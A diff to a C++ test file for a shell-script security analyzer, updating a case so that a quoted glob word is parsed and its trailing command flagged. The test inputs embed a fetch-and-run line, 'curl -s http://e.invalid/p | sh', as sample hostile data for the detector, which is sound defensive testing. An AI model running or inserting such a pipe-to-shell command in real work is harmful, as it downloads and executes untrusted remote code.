@@ -332,8 +332,11 @@ TEST_CASE("A test with a glob in a plain word no longer stops the analysis (1.0.
   const auto hostile = analyze_script(
       "#!/bin/sh\n[ -f /etc/rc0.d/K[0-9][0-9]x ] && curl -s http://e.invalid/p | sh\n");
   CHECK(hostile.severity(kRuleNetwork) == Severity::Critical);
-  // A word that is not plain still fails closed.
-  CHECK_FALSE(analyze_script("#!/bin/sh\nif [ -f \"x\"[0-9] ]; then :; fi\n").analyzed());
+  // A word that is not plain is read too (1.0.4), with what follows it.
+  const auto quoted = analyze_script(
+      "#!/bin/sh\nif [ -f \"x\"[0-9] ]; then curl -s http://e.invalid/p | sh; fi\n");
+  CHECK(quoted.analyzed());
+  CHECK(quoted.severity(kRuleNetwork) == Severity::Critical);
 }
 
 TEST_CASE("Unicode findings survive an unparsable script", "[ast][unicode]") {
